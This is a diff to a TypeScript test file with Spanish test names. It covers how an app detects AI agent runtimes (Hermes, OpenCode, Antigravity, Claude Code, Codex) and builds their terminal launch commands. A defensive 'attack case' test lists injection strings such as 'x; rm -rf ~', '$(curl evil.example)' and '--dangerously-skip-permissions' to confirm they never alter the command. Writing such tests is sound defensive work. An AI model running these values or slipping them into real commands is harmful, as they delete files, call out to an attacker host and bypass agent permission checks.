@@ -110,13 +110,16 @@ describe("runtimeOf y listedAgents", () => {
     expect(runtimeOf(agent({ runtime: undefined, role: "Hermes subagent" }))).toBe("hermes");
     expect(runtimeOf(agent({ runtime: undefined, role: "OpenCode session" }))).toBe("opencode");
     expect(runtimeOf(agent({ runtime: undefined, role: "Antigravity" }))).toBe("antigravity");
+    expect(runtimeOf(agent({ runtime: undefined, role: "Claude Code" }))).toBe("claude");
+    expect(runtimeOf(agent({ runtime: undefined, role: "Claude Code session" }))).toBe("claude");
+    expect(runtimeOf(agent({ runtime: undefined, role: "Codex session" }))).toBe("codex");
     expect(runtimeOf(agent({ runtime: undefined, role: "otro" }))).toBeNull();
     expect(runtimeOf(agent({ source: "manual", role: "Hermes agent" }))).toBeNull();
     expect(listedAgents(building([agent({ runtime: undefined, role: "otro" })]))).toEqual([]);
   });
 
-  it("insignias Hermes / OpenCode / Antigravity", () => {
-    expect(AGENT_RUNTIME_LABELS).toEqual({ hermes: "Hermes", opencode: "OpenCode", antigravity: "Antigravity" });
+  it("insignias Hermes / OpenCode / Antigravity / Claude Code / Codex", () => {
+    expect(AGENT_RUNTIME_LABELS).toEqual({ hermes: "Hermes", opencode: "OpenCode", antigravity: "Antigravity", claude: "Claude Code", codex: "Codex" });
   });
 });
 
@@ -132,14 +135,26 @@ describe("agentActivity", () => {
   });
 });
 
+const NON_HERMES: ReadonlyArray<readonly [AgentRuntime, string]> = [
+  ["opencode", "OpenCode"],
+  ["opencode", "OpenCode session"],
+  ["antigravity", "Antigravity"],
+  ["antigravity", "Antigravity session"],
+  ["claude", "Claude Code"],
+  ["claude", "Claude Code session"],
+  ["codex", "Codex"],
+  ["codex", "Codex session"],
+];
+
 describe("agentTerminalBlock: qué agentes se abren en una terminal", () => {
   it("los perfiles de Hermes se abren", () => {
     expect(agentTerminalBlock(agent())).toBeNull();
   });
 
-  it("OpenCode y Antigravity son solo visibles por ahora", () => {
-    expect(agentTerminalBlock(agent({ runtime: "opencode", role: "OpenCode session" }))).toContain("solo visible por ahora");
-    expect(agentTerminalBlock(agent({ runtime: "antigravity", role: "Antigravity" }))).toContain("solo visible por ahora");
+  it("OpenCode, Antigravity, Claude Code y Codex se abren, como app o como sesión", () => {
+    for (const [runtime, role] of NON_HERMES) {
+      expect(agentTerminalBlock(agent({ runtime, role })), role).toBeNull();
+    }
   });
 
   it("los subagentes tienen su propio motivo", () => {
@@ -181,10 +196,27 @@ describe("agentLaunchCommand: el comando que se escribe en la terminal", () => {
     }
   });
 
-  it("solo los perfiles de Hermes tienen comando", () => {
+  it("los subagentes de Hermes y los agentes manuales no tienen comando", () => {
     expect(agentLaunchCommand(agent({ role: "Hermes subagent" }))).toBeNull();
-    expect(agentLaunchCommand(agent({ runtime: "opencode", role: "OpenCode session" }))).toBeNull();
     expect(agentLaunchCommand(agent({ source: "manual" }))).toBeNull();
+    expect(agentLaunchCommand(agent({ source: "manual", runtime: undefined, role: "OpenCode" }))).toBeNull();
+  });
+
+  it("OpenCode, Antigravity, Claude Code y Codex lanzan su binario fijo: opencode, agy, claude o codex", () => {
+    const expected: Record<string, string> = { opencode: "opencode", antigravity: "agy", claude: "claude", codex: "codex" };
+    for (const [runtime, role] of NON_HERMES) {
+      expect(agentLaunchCommand(agent({ runtime, role, name: "Mi sesión" })), role).toBe(expected[runtime]);
+    }
+  });
+
+  it("caso de ataque: en los runtimes que no son Hermes, un nombre o un modelo hostil no cambia el comando", () => {
+    const expected: Record<string, string> = { opencode: "opencode", antigravity: "agy", claude: "claude", codex: "codex" };
+    for (const [runtime, role] of NON_HERMES) {
+      for (const hostile of ["x; rm -rf ~", "$(curl evil.example)", "`id`", "a\nwhoami", "a\rwhoami", "--dangerously-skip-permissions"]) {
+        const command = agentLaunchCommand(agent({ runtime, role, name: hostile, model: hostile, task: hostile }));
+        expect(command, `${role} ${JSON.stringify(hostile)}`).toBe(expected[runtime]);
+      }
+    }
   });
 });
 
